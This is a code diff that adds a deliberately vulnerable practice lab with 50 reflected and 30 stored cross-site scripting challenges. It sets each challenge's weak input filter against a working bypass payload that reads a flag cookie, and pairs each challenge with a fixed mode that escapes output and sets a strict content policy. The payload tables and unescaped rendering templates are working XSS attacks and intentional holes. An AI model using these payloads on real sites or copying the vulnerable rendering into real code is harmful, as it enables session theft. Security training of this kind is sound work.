@@ -260,6 +260,147 @@ function findFlag(res) {
   });
 })();
 
+
+// ---------------------------------------------------------------- Cross-site scripting (50 reflected + 30 stored)
+// Proof is a real browser: the flag lives in a cookie of the page, so only script running in the page can read it
+// (verify-xss.py drives Chromium and waits for an alert() whose text contains the flag).
+const ent = (t) => [...t].map((c) => '&#' + c.charCodeAt(0) + ';').join('');
+const AL = 'alert(document.cookie)';
+const XF = {
+  none:      { desc: 'no filter',                                     run: (q) => q },
+  noscript:  { desc: '<script is stripped',                           run: (q) => q.replace(/<\s*\/?\s*script/gi, '') },
+  noon:      { desc: 'on*= event handlers are stripped',              run: (q) => q.replace(/on[a-z]+\s*=/gi, '') },
+  nospace:   { desc: 'whitespace is stripped',                        run: (q) => q.replace(/[ \t\r\n]/g, '') },
+  upper:     { desc: 'the value is upper-cased',                      run: (q) => q.toUpperCase() },
+  nolt:      { desc: '< and > are HTML-encoded',                      run: (q) => q.replace(/</g, '&lt;').replace(/>/g, '&gt;') },
+  noparen:   { desc: 'parentheses are stripped',                      run: (q) => q.replace(/[()]/g, '') },
+  noslash:   { desc: 'slashes are stripped',                          run: (q) => q.replace(/\//g, '') },
+  escsq:     { desc: "single quotes are backslash-escaped",           run: (q) => q.replace(/'/g, "\\'") },
+  escdq:     { desc: 'double quotes are backslash-escaped',           run: (q) => q.replace(/"/g, '\\"') },
+  nokeyword: { desc: 'the word alert is blocked',                     run: (q) => (/alert/i.test(q) ? null : q) },
+  mixedcase: { desc: 'the exact text javascript: is blocked',         run: (q) => (/javascript:/.test(q) ? null : q) },
+  newline:   { desc: 'javascript: is stripped (case-insensitive)',    run: (q) => q.replace(/javascript:/gi, '') },
+  nodot:     { desc: 'dots are stripped',                             run: (q) => q.replace(/\./g, '') },
+  nodq:      { desc: 'double quotes are removed',                     run: (q) => q.replace(/"/g, '') },
+};
+// the active-content snippet for "I am between tags" for a filter
+const SNIP = {
+  none:     '<img src=x onerror=' + AL + '>',
+  noscript: '<svg onload=' + AL + '>',
+  noon:     '<script>' + AL + '</script>',
+  nospace:  '<svg/onload=' + AL + '>',
+  upper:    '<img src=x onerror=' + ent(AL) + '>',
+};
+const JSQ = (q) => ({
+  none:      q + ';' + AL + ';//',
+  noparen:   q + ';onerror=alert;throw document.cookie;//',
+  noslash:   q + ';' + AL + ';' + q,
+  esc:       '\\' + q + ';' + AL + ';//',
+  nokeyword: q + ';prompt(document.cookie);//',
+});
+// [context key] -> { filters, payload(filter) }
+const XCTX = {
+  html:      { filters: ['none', 'noscript', 'noon', 'nospace', 'upper'], pay: (f) => SNIP[f] },
+  'attr-dq': { filters: ['none', 'noscript', 'noon', 'nospace', 'nolt'], pay: (f) => ({ none: '"><img src=x onerror=' + AL + '>', noscript: '"><svg onload=' + AL + '>', noon: '"><script>' + AL + '</script>', nospace: '"/autofocus/onfocus=' + AL + '//', nolt: '" autofocus onfocus=' + AL + ' x="' })[f] },
+  'attr-sq': { filters: ['none', 'noscript', 'noon', 'nospace', 'nolt'], pay: (f) => ({ none: "'><img src=x onerror=" + AL + '>', noscript: "'><svg onload=" + AL + '>', noon: "'><script>" + AL + '</script>', nospace: "'/autofocus/onfocus=" + AL + '//', nolt: "' autofocus onfocus=" + AL + " x='" })[f] },
+  'attr-unq': { filters: ['none', 'noscript', 'noon', 'nospace', 'nolt'], pay: (f) => ({ none: 'x onfocus=' + AL + ' autofocus', noscript: 'x><svg onload=' + AL + '>', noon: 'x><script>' + AL + '</script>', nospace: 'x\fautofocus\fonfocus=' + AL, nolt: 'x autofocus onfocus=' + AL })[f] },
+  'js-sq':   { filters: ['none', 'noparen', 'noslash', 'escsq', 'nokeyword'], pay: (f) => JSQ("'")[f === 'escsq' ? 'esc' : f] },
+  'js-dq':   { filters: ['none', 'noparen', 'noslash', 'escdq', 'nokeyword'], pay: (f) => JSQ('"')[f === 'escdq' ? 'esc' : f] },
+  href:      { filters: ['none', 'mixedcase', 'newline', 'noparen', 'nodot'], click: '#lnk', pay: (f) => ({ none: 'javascript:' + AL, mixedcase: 'JaVaScRiPt:' + AL, newline: 'java\nscript:' + AL, noparen: 'javascript:onerror=alert;throw document.cookie', nodot: "javascript:alert(document['cookie'])" })[f] },
+  textarea:  { filters: ['none', 'noscript', 'noon', 'nospace', 'upper'], pay: (f) => (f === 'upper' ? '</TEXTAREA>' : '</textarea>') + SNIP[f] },
+  title:     { filters: ['none', 'noscript', 'noon', 'nospace', 'upper'], pay: (f) => (f === 'upper' ? '</TITLE>' : '</title>') + SNIP[f] },
+  comment:   { filters: ['none', 'noscript', 'noon', 'nospace', 'upper'], pay: (f) => '-->' + SNIP[f] },
+  jsonscript: { filters: ['none', 'noparen', 'noslash', 'escdq', 'nodq'], pay: (f) => ({ none: '"};' + AL + ';//', noparen: '"};onerror=alert;throw document.cookie;//', noslash: '"};' + AL + ';var z={"z":"', escdq: '\\"};' + AL + ';//', nodq: '</script><script>' + AL + '</script>' })[f] },
+};
+const escHtml = (t) => String(t).replace(/[&<>"']/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' })[c]);
+const jsStr = (t) => JSON.stringify(String(t)).replace(/</g, '\\u003c');
+const safeUrl = (t) => (/^(https?:\/\/|\/)/i.test(t) ? t : '#');
+
+// How each context places the value into the page. `q` is the (filtered) value; fixed pages encode it.
+const RENDER = {
+  html:       (q, f) => `<div id="out">Results for: ${f ? escHtml(q) : q}</div>`,
+  'attr-dq':  (q, f) => `<input name="q" value="${f ? escHtml(q) : q}">`,
+  'attr-sq':  (q, f) => `<input name='q' value='${f ? escHtml(q) : q}'>`,
+  'attr-unq': (q, f) => `<input name=q value=${f ? '"' + escHtml(q) + '"' : q}>`,
+  'js-sq':    (q, f) => `<script>var q=${f ? jsStr(q) : "'" + q + "'"};document.title=String(q).length;</script>`,
+  'js-dq':    (q, f) => `<script>var q=${f ? jsStr(q) : '"' + q + '"'};document.title=String(q).length;</script>`,
+  href:       (q, f) => `<a id="lnk" href="${f ? escHtml(safeUrl(q)) : q}">Continue</a>`,
+  textarea:   (q, f) => `<textarea name="q">${f ? escHtml(q) : q}</textarea>`,
+  title:      (q, f) => `<p>page</p>`,
+  comment:    (q, f) => `<!-- query: ${f ? escHtml(q) : q} -->`,
+  jsonscript: (q, f) => `<script>var d={"m":"${f ? jsStr(q).slice(1, -1) : q}"};</script>`,
+};
+function xssPage(d, res, q, fixed, extraBody) {
+  const ck = `lab_flag=${d.flag}; Path=/api/v1/labs/${d.id}; SameSite=Lax` + (fixed ? '; HttpOnly' : '');
+  res.setHeader('Set-Cookie', ck);
+  res.setHeader('Content-Security-Policy', fixed ? "default-src 'none'; style-src 'unsafe-inline'" : "script-src 'self' 'unsafe-inline' 'unsafe-eval'");
+  res.type('html');
+  const t = d.variant.ctx === 'title' ? `<title>Search: ${fixed ? escHtml(q) : q}</title>` : '<title>Search</title>';
+  return res.send(`<!doctype html><html><head><meta charset="utf-8">${t}</head><body>${RENDER[d.variant.ctx](q, fixed)}${extraBody || ''}</body></html>`);
+}
+
+(function xssReflected() {
+  let n = 0;
+  for (const ctx of Object.keys(XCTX).filter((k) => k !== 'jsonscript')) {
+    for (const filter of XCTX[ctx].filters) {
+      n++;
+      const id = 'XSS-R-' + String(n).padStart(3, '0');
+      add({
+        id, sub: 'Reflected XSS', fix: 'xss', auth: false, cwe: 'CWE-79', sev: n % 7 === 0 ? 'P2 High' : 'P3 Medium', owasp: 'A03:2021',
+        technique: `Reflected XSS in a ${ctx} context; ${XF[filter].desc}`, title: `Search results page (${ctx})`, browser: true,
+        variant: { ctx, filter }, hint: 'A search page that echoes the q parameter. A session cookie on the page holds the flag.',
+        handle(req, res) {
+          let q = String(req.query.q || '');
+          if (this.fixedNow) return xssPage(this, res, q, true);
+          q = XF[filter].run(q);
+          if (q === null) return rejected(res, 'Blocked by input filter');
+          return xssPage(this, res, q, false);
+        },
+        browserPlan() { return { goto: `/api/v1/labs/${this.id}?q=${encodeURIComponent(XCTX[ctx].pay(filter))}`, click: XCTX[ctx].click || null }; },
+      });
+    }
+  }
+})();
+
+(function xssStored() {
+  let n = 0;
+  const ctxs = ['html', 'attr-dq', 'js-sq', 'href', 'textarea', 'jsonscript'];
+  const STORE_RENDER = {
+    html:       (list, f) => `<ul>${list.map((c) => `<li>${f ? escHtml(c) : c}</li>`).join('')}</ul>`,
+    'attr-dq':  (list, f) => list.map((c) => `<input class="c" value="${f ? escHtml(c) : c}">`).join(''),
+    'js-sq':    (list, f) => list.map((c) => `<script>var last=${f ? jsStr(c) : "'" + c + "'"};</script>`).join(''),
+    href:       (list, f) => list.map((c) => `<a id="lnk" href="${f ? escHtml(safeUrl(c)) : c}">website</a>`).join(''),
+    textarea:   (list, f) => list.map((c) => `<textarea>${f ? escHtml(c) : c}</textarea>`).join(''),
+    jsonscript: (list, f) => list.map((c) => `<script>var d={"m":"${f ? jsStr(c).slice(1, -1) : c}"};</script>`).join(''),
+  };
+  for (const ctx of ctxs) {
+    for (const filter of XCTX[ctx].filters) {
+      n++;
+      const id = 'XSS-S-' + String(n).padStart(3, '0');
+      const store = [];
+      add({
+        id, sub: 'Stored XSS', fix: 'xss', auth: false, cwe: 'CWE-79', sev: n % 5 === 0 ? 'P1 Critical' : 'P2 High', owasp: 'A03:2021',
+        technique: `Stored XSS rendered in a ${ctx} context; ${XF[filter].desc}`, title: `Guestbook (${ctx})`, browser: true,
+        variant: { ctx, filter }, hint: 'POST {text} to add an entry; GET shows all entries to the next visitor. A cookie on the page holds the flag.',
+        handle(req, res) {
+          if (req.method === 'POST') {
+            let t = String((req.body || {}).text || '').slice(0, 500);
+            if (!this.fixedNow) { t = XF[filter].run(t); if (t === null) return rejected(res, 'Blocked by input filter'); }
+            store.push(t); if (store.length > 20) store.shift();
+            return res.json({ success: true, data: { stored: true } });
+          }
+          const fixed = this.fixedNow;
+          res.setHeader('Set-Cookie', `lab_flag=${this.flag}; Path=/api/v1/labs/${this.id}; SameSite=Lax` + (fixed ? '; HttpOnly' : ''));
+          res.setHeader('Content-Security-Policy', fixed ? "default-src 'none'; style-src 'unsafe-inline'" : "script-src 'self' 'unsafe-inline' 'unsafe-eval'");
+          res.type('html');
+          return res.send(`<!doctype html><html><head><meta charset="utf-8"><title>Guestbook</title></head><body>${STORE_RENDER[ctx](store, fixed)}</body></html>`);
+        },
+        browserPlan() { return { post: { path: `/api/v1/labs/${this.id}`, body: { text: XCTX[ctx].pay(filter) } }, goto: `/api/v1/labs/${this.id}`, click: XCTX[ctx].click || null }; },
+      });
+    }
+  }
+})();
+
 // ---------------------------------------------------------------- install
 // Later classes register themselves into `defs` above this line (see classes added below).
 
